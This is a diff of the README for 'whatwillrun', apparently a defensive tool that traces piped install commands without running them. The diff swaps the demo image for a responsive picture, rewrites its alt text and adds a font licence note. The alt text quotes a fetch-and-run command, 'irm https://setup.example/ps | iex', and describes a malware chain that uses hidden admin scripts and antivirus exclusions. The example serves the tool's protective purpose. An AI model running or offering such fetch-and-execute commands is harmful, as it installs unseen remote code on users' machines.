@@ -4,7 +4,10 @@
 
 English · [Français](README.fr.md)
 
-<img src="docs/demo.svg" width="100%" alt="whatwillrun reads the command irm https://setup.example/ps | iex. It shows seven steps: your command, a PowerShell script, a script hidden inside it, update.ps1 run as administrator in a hidden window, another hidden script, and two programs unknown to VirusTotal. The answer is STOP, with four reasons.">
+<picture>
+  <source media="(max-width: 600px)" srcset="docs/demo-phone.svg">
+  <img src="docs/demo.svg" width="100%" alt="The camera falls into the command irm https://setup.example/ps | iex. Inside the address there is an encrypted PowerShell script, which hides a second one, which starts update.ps1 as administrator in a hidden window. That script is encrypted too: it tells the antivirus to ignore a folder and unpacks 1.exe there, a program unknown to VirusTotal. A STOP sign covers the screen, then the seven steps and four reasons are listed.">
+</picture>
 
 `irm … | iex` and `curl … | sh` run a page that you have not seen. That page often fetches another script, which fetches a program. whatwillrun follows the whole chain without running any of it, shows you each step and where it comes from, and gives one of three answers.
 
@@ -159,4 +162,4 @@ I looked for one that took any command and followed it to the end, and did not f
 
 A wrong answer is the most useful thing you can send me: [open an issue](https://github.com/a12-shift/whatwillrun/issues/new/choose) with the command. [CONTRIBUTING.md](CONTRIBUTING.md) explains how the code is organised. For a way to fool the tool, see [SECURITY.md](SECURITY.md).
 
-[MIT](LICENSE)
+[MIT](LICENSE). The pictures use the font JetBrains Mono, under the [Open Font License](docs/font-license.txt).
